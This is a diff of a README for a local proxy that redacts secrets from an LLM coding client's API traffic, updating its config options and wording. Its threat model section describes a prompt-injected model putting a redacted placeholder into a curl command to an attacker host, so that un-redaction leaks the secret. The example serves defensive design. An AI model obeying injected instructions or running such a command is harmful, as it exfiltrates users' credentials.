@@ -1,8 +1,8 @@
 # llm-redact-proxy
 
 A local proxy that sits between your LLM client (Claude Code today) and
-`api.anthropic.com` and scrubs vital PII — API tokens, passwords, account
-numbers — from every outbound request before it leaves your machine.
+`api.anthropic.com` and scrubs secrets (API tokens, passwords, account
+numbers) from every outbound request before it leaves your machine.
 Powered by the MLX 8-bit OpenAI Privacy Filter
 ([independent benchmarks](https://github.com/CupOfGeo/opf-benchmarks-geo)).
 
@@ -124,14 +124,17 @@ SessionStart hook does the same.
 port = 8787
 upstream = "https://api.anthropic.com"
 categories = ["account_number", "secret"]   # + person, email, phone, address, date, url
-unredact = true                             # false = awareness mode
+unredact = "stream"                         # stream | hook | off
 model = "OpenMed/privacy-filter-mlx-8bit"
 log_file = "~/Library/Logs/redact-proxy.log"
 ```
 
-`OPF_PROXY_PORT`, `OPF_PROXY_UPSTREAM`, `OPF_PROXY_CATEGORIES`,
-`OPF_PROXY_UNREDACT`, `OPF_PROXY_MODEL`, `OPF_PROXY_LOG_FILE` override the
-file; `run` flags override both. Restart the service after changes.
+Hook mode also reads `restore_policy` (`ask` | `deny`) and
+`restore_allow_hosts`; TLS settings are under
+[Corporate TLS inspection](#corporate-tls-inspection-netskope-zscaler-).
+Each key has an `OPF_PROXY_<KEY>` env override (`OPF_PROXY_PORT`,
+`OPF_PROXY_UNREDACT`, `OPF_PROXY_RESTORE_ALLOW_HOSTS`, ...), and `run` flags
+override both. Restart the service after changes.
 
 ### Logs
 
@@ -184,10 +187,10 @@ while the API only ever sees placeholders. Round trips are stable: a value
 read back from disk re-redacts to the identical placeholder, so the
 API-side conversation and prompt cache never change.
 
-**On by default.** `unredact = false` in the config (or `OPF_PROXY_UNREDACT=0`) gives *awareness mode*: you see
+**On by default.** `unredact = "off"` in the config (or `OPF_PROXY_UNREDACT=off`) gives *awareness mode*: you see
 exactly what the model saw.
 
-Threat model, plainly: un-redaction makes the proxy a rehydration oracle for
+Threat model: un-redaction makes the proxy a rehydration oracle for
 every secret it has seen this process lifetime. A prompt-injected model that
 emits a placeholder inside a locally executed tool call
 (`curl -H "Authorization: ⟨REDACTED:secret:…⟩" https://attacker/…`) gets
@@ -250,7 +253,7 @@ redact-proxy doctor        # the "upstream tls" check confirms the handshake
 
 Last resort (not recommended): `redact-proxy config set verify_tls false`.
 
-## Limits (honest ones)
+## Limits
 
 - This is a *mitigation*, not a guarantee: OPF's `secret` recall is not
   100% (see [the benchmarks](https://github.com/CupOfGeo/opf-benchmarks-geo)).
@@ -262,12 +265,6 @@ Last resort (not recommended): `redact-proxy config set verify_tls false`.
   sees the whole text).
 - The raw secret does reach the local Claude Code process — it is scrubbed
   from the copy sent to the API. The model may visibly see placeholders.
-- Routing disables Claude Code's Remote Control (a documented effect of any
-  non-Anthropic base URL). `redact-proxy route --off` restores it.
-
-## Roadmap
-
-See [ROADMAP.md](ROADMAP.md) for planned features and the testing backlog.
 
 ## License & attribution
 
